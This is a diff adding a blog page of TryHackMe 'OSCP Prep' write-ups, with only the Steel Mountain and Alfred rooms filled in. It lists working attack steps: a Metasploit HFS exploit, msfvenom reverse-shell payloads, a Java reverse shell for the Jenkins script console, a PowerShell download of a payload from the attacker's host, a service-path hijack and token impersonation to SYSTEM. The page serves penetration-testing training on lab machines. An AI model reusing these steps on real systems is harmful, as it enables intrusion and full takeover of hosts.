@@ -1,0 +1,225 @@
+<!DOCTYPE html>
+<html lang="en">
+
+  <head>
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1">
+  <!-- <meta name="viewport" content="width=device-width, initial-scale=1"> -->
+
+  <!-- <title>Manh-Dung Nguyen  - TryHackMe Writeups - OSCP Prep Path</title> -->
+    <div class="wrapper">
+    
+      <a href="https://github.com/strongcourage" target="_blank"><span class="icon"><svg viewBox="0 0 16 16" width="16px" height="16px"><path fill="#828282" d="M7.999,0.431c-4.285,0-7.76,3.474-7.76,7.761 c0,3.428,2.223,6.337,5.307,7.363c0.388,0.071,0.53-0.168,0.53-0.374c0-0.184-0.007-0.672-0.01-1.32 c-2.159,0.469-2.614-1.04-2.614-1.04c-0.353-0.896-0.862-1.135-0.862-1.135c-0.705-0.481,0.053-0.472,0.053-0.472 c0.779,0.055,1.189,0.8,1.189,0.8c0.692,1.186,1.816,0.843,2.258,0.645c0.071-0.502,0.271-0.843,0.493-1.037 C4.86,11.425,3.049,10.76,3.049,7.786c0-0.847,0.302-1.54,0.799-2.082C3.768,5.507,3.501,4.718,3.924,3.65 c0,0,0.652-0.209,2.134,0.796C6.677,4.273,7.34,4.187,8,4.184c0.659,0.003,1.323,0.089,1.943,0.261 c1.482-1.004,2.132-0.796,2.132-0.796c0.423,1.068,0.157,1.857,0.077,2.054c0.497,0.542,0.798,1.235,0.798,2.082 c0,2.981-1.814,3.637-3.543,3.829c0.279,0.24,0.527,0.713,0.527,1.437c0,1.037-0.01,1.874-0.01,2.129 c0,0.208,0.14,0.449,0.534,0.373c3.081-1.028,5.302-3.935,5.302-7.362C15.76,3.906,12.285,0.431,7.999,0.431z"/></svg>
+</span></a>
+
+    
+    
+      <a href="https://twitter.com/dungnm1710" target="_blank"><span class="icon"><svg viewBox="0 0 16 16" width="16px" height="16px"><path fill="#828282" d="M15.969,3.058c-0.586,0.26-1.217,0.436-1.878,0.515c0.675-0.405,1.194-1.045,1.438-1.809c-0.632,0.375-1.332,0.647-2.076,0.793c-0.596-0.636-1.446-1.033-2.387-1.033c-1.806,0-3.27,1.464-3.27,3.27 c0,0.256,0.029,0.506,0.085,0.745C5.163,5.404,2.753,4.102,1.14,2.124C0.859,2.607,0.698,3.168,0.698,3.767 c0,1.134,0.577,2.135,1.455,2.722C1.616,6.472,1.112,6.325,0.671,6.08c0,0.014,0,0.027,0,0.041c0,1.584,1.127,2.906,2.623,3.206 C3.02,9.402,2.731,9.442,2.433,9.442c-0.211,0-0.416-0.021-0.615-0.059c0.416,1.299,1.624,2.245,3.055,2.271 c-1.119,0.877-2.529,1.4-4.061,1.4c-0.264,0-0.524-0.015-0.78-0.046c1.447,0.928,3.166,1.469,5.013,1.469 c6.015,0,9.304-4.983,9.304-9.304c0-0.142-0.003-0.283-0.009-0.423C14.976,4.29,15.531,3.714,15.969,3.058z"/></svg>
+</span></a>
+
+    
+    
+      <a href="https://www.linkedin.com/in/strongcourage" target="_blank"><span class="icon"><svg viewBox="0 50 512 512" width="16px" height="16px">
+<path fill="#828282" d="M150.65,100.682c0,27.992-22.508,50.683-50.273,50.683c-27.765,0-50.273-22.691-50.273-50.683 C50.104,72.691,72.612,50,100.377,50C128.143,50,150.65,72.691,150.65,100.682z M143.294,187.333H58.277V462h85.017V187.333z M279.195,187.333h-81.541V462h81.541c0,0,0-101.877,0-144.181c0-38.624,17.779-61.615,51.807-61.615 c31.268,0,46.289,22.071,46.289,61.615c0,39.545,0,144.181,0,144.181h84.605c0,0,0-100.344,0-173.915 s-41.689-109.131-99.934-109.131s-82.768,45.369-82.768,45.369V187.333z"/>
+</svg></span></a>
+    
+
+  </div>
+  <!-- <meta name="description" content="Here I document the key steps to root machines on TryHackMe, focusing on the “OSCP Preparation” learning path that contains 18 machines. I will add detailed ..."> -->
+  <link rel="stylesheet" href="/assets/main.css">
+  <!-- <link rel="canonical" href="http://localhost:4000/2020/04/11/tryhackmeoscp.html"> -->
+</head>
+
+  <body>
+    <header class="site-header" role="banner">
+
+  <div class="wrapper">
+
+    <a class="site-title" href="/">Manh-Dung Nguyen</a>
+
+    <nav class="site-nav">
+      <span class="menu-icon">
+        <svg viewBox="0 0 18 15" width="18px" height="15px">
+          <path fill="#424242" d="M18,1.484c0,0.82-0.665,1.484-1.484,1.484H1.484C0.665,2.969,0,2.304,0,1.484l0,0C0,0.665,0.665,0,1.484,0 h15.031C17.335,0,18,0.665,18,1.484L18,1.484z"/>
+          <path fill="#424242" d="M18,7.516C18,8.335,17.335,9,16.516,9H1.484C0.665,9,0,8.335,0,7.516l0,0c0-0.82,0.665-1.484,1.484-1.484 h15.031C17.335,6.031,18,6.696,18,7.516L18,7.516z"/>
+          <path fill="#424242" d="M18,13.516C18,14.335,17.335,15,16.516,15H1.484C0.665,15,0,14.335,0,13.516l0,0 c0-0.82,0.665-1.484,1.484-1.484h15.031C17.335,12.031,18,12.696,18,13.516L18,13.516z"/>
+        </svg>
+      </span>
+
+      <div class="trigger">
+        
+          
+          <a class="page-link" href="/blog/">Blog</a>
+          
+        
+          
+        
+          
+        
+          
+          <a class="page-link" href="/pentest/">Pentest</a>
+          
+        
+          
+          <a class="page-link" href="/pubs/">Publications</a>
+          
+        
+          
+          <a class="page-link" href="/whoami/">Whoami</a>
+          
+        
+          
+        
+      </div>
+    </nav>
+
+  </div>
+
+</header>
+
+
+    <main class="page-content" aria-label="Content">
+      <div class="wrapper">
+        <article class="post h-entry" itemscope itemtype="http://schema.org/BlogPosting">
+
+  <header class="post-header">
+    <h1 class="post-title p-name" itemprop="name headline">TryHackMe Writeups - OSCP Prep Path</h1>
+    <p class="post-meta">
+      <time class="dt-published" datetime="2020-04-11T00:00:00+02:00" itemprop="datePublished">
+        
+        Apr 11, 2020
+      </time>
+      </p>
+  </header>
+
+  <div class="post-content e-content" itemprop="articleBody">
+    <p>Here I document the key steps to root machines on <a href="https://tryhackme.com/">TryHackMe</a>, focusing on the “OSCP Preparation” learning path that contains 18 machines. I will add detailed explanation whenever I have time.</p>
+
+<h2 id="a---introduction">A - Introduction</h2>
+<h3 id="1-kali-machine">1. Kali Machine</h3>
+<p>Deploy and control your own Kali Linux machine directly from your browser.</p>
+<h3 id="2-openvpn">2. OpenVPN</h3>
+<p>The OpenVPN room will guide you to connect to the network in order to access deployed machines.</p>
+
+<h2 id="b---getting-started">B - Getting Started</h2>
+<h3 id="3-vulnersity">3. Vulnersity</h3>
+<h3 id="4-blue">4. Blue</h3>
+<h3 id="5-kenobi">5. Kenobi</h3>
+
+<h2 id="c---proving-it">C - Proving It</h2>
+<h3 id="6-steel-mountain">6. Steel Mountain</h3>
+<div class="highlighter-rouge"><pre class="highlight"><code>@ http://10.10.141.130:8080/ -&gt; HttpFileServer 2.3
+- Rejetto HTTP File Server (HFS) 2.3.x - Remote Command Execution (https://www.exploit-db.com/exploits/39161)
+MSF&gt; use exploit/windows/http/rejetto_hfs_exec
+MSF&gt; set RHOSTS 10.10.141.130
+MSF&gt; set RPORT 443
+MSF&gt; exploit
+meterpreter &gt; cd "C:\Users\bill\Desktop"
+meterpreter &gt; upload /root/OSCP/PE/PowerUp.ps1
+C:\Users\bill\Desktop&gt; powershell.exe -exec bypass -Command "&amp; {Import-Module .\PowerUp.ps1; Invoke-AllChecks}"
+-&gt; Checking for unquoted service paths...
+ServiceName    : AdvancedSystemCareService9
+Path           : C:\Program Files (x86)\IObit\Advanced 
+                 SystemCare\ASCService.exe
+ModifiablePath : @{ModifiablePath=C:\; IdentityReference=BUILTIN\Users; 
+                 Permissions=AppendData/AddSubdirectory}
+StartName      : LocalSystem
+AbuseFunction  : Write-ServiceBinary -Name 'AdvancedSystemCareService9' -Path 
+                 &lt;HijackPath&gt;
+CanRestart     : True
+$ msfvenom -p windows/shell_reverse_tcp LHOST=10.11.2.147 LPORT=443 -e x86/shikata_ga_nai -f exe -o Advanced.exe
+meterpreter &gt; cd "C:\Program Files (x86)\IObit"
+meterpreter &gt; upload /root/OSCP/Advanced.exe
+
+C:\Program Files (x86)\IObit&gt;sc stop AdvancedSystemCareService9
+C:\Program Files (x86)\IObit&gt;sc start AdvancedSystemCareService9
+
+$ nc -lvnp 443 -&gt; SYSTEM
+==============================
+- download winPEAS.exe (https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/blob/master/winPEAS/winPEASexe/winPEAS/bin/Release/winPEAS.exe)
+meterpreter &gt; upload /root/OSCP/PE/winPEAS.exe
+C:\Program Files (x86)\IObit&gt;winPEAS.exe
+[?] Check if you can overwrite some service binary or perform a DLL hijacking, also check for unquoted paths https://book.hacktricks.xyz/windows/windows-local-privilege-escalation#services
+    AdvancedSystemCareService9(IObit - Advanced SystemCare Service 9)[C:\Program Files (x86)\IObit\Advanced SystemCare\ASCService.exe] - Auto - Stopped - No quotes and Space detected
+</code></pre>
+</div>
+<h3 id="7-alfred">7. Alfred</h3>
+<div class="highlighter-rouge"><pre class="highlight"><code>@ http://10.10.16.248
+@ http://10.10.16.248:8080/login?from=%2F (admin/admin)
+- Manage Jenkins -&gt; Script Console -&gt; @ http://10.10.16.248:8080/script
+(https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
+String host="10.11.2.147";
+int port=8044;
+String cmd="cmd.exe";
+Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()&gt;0)so.write(pi.read());while(pe.available()&gt;0)so.write(pe.read());while(si.available()&gt;0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
+
+$ msfvenom -p windows/meterpreter/reverse_tcp -a x86 --encoder x86/shikata_ga_nai LHOST=10.11.2.147 LPORT=443 -f exe -o alfred.exe
+$ nc -lvnp 8044
+- After getting user.txt, convert to MSF shell for PE (https://www.offensive-security.com/metasploit-unleashed/fun-incognito/)
+C:\Program Files (x86)\Jenkins&gt;powershell "(New-Object System.Net.WebClient).Downloadfile('http://10.11.2.147/PE/alfred.exe','alfred.exe')"
+
+MSF&gt; use exploit/multi/handler
+MSF&gt; set PAYLOAD windows/meterpreter/reverse_tcp
+MSF&gt; set LHOST 10.11.2.147
+MSF&gt; set LPORT 443
+MSF&gt; exploit
+
+C:\Program Files (x86)\Jenkins&gt;alfred.exe
+meterpreter &gt; load incognito
+Loading extension incognito...Success.
+meterpreter &gt; list_tokens -g
+meterpreter &gt; impersonate_token "BUILTIN\Administrators" 
+[-] Warning: Not currently running as SYSTEM, not all tokens will be available
+             Call rev2self if primary process token is SYSTEM
+[+] Delegation token available
+[+] Successfully impersonated user NT AUTHORITY\SYSTEM
+meterpreter &gt; getuid
+Server username: NT AUTHORITY\SYSTEM
+meterpreter &gt; sysinfo
+Computer        : ALFRED
+OS              : Windows 7 (6.1 Build 7601, Service Pack 1).
+Architecture    : x64
+System Language : en_US
+Domain          : WORKGROUP
+Logged On Users : 1
+Meterpreter     : x86/windows
+- migrate from meterpreter x86 to x64
+meterpreter &gt; ps
+1348  668   amazon-ssm-agent.exe  x64   0        NT AUTHORITY\SYSTEM           C:\Program Files\Amazon\SSM\amazon-ssm-agent.exe
+meterpreter &gt; migrate 1348
+[*] Migrating from 2156 to 1348...
+[*] Migration completed successfully.
+meterpreter &gt; getuid
+Server username: NT AUTHORITY\SYSTEM
+$ type "C:\Windows\System32\config\root.txt"
+</code></pre>
+</div>
+
+  </div>
+
+  <!-- START OF RELEVANT PART -->
+  <div
+    class="just-comments"
+    data-allowguests="true"
+    data-apikey="e3ed0be3-eba9-47f3-bebe-b66a36d69a3b">
+  </div>
+  <!-- END OF RELEVANT PART -->
+
+  <a class="u-url" href="/2020/04/11/tryhackmeoscp.html" hidden></a>
+</article>
+
+      </div>
+    </main>
+
+  </body>
+
+  <footer class="site-footer">
+
+<center>
+<a href='https://clustrmaps.com/site/1ae0j'  title='Visit tracker'><img src='//clustrmaps.com/map_v2.png?cl=8ec07c&w=384&t=n&d=xE6teuzDm91acciPP_WYoNhOMAHZqiOgAN7uOih7VnQ&co=282828'/></a>
+</center>
+  
+</footer>
+
+
+</html>
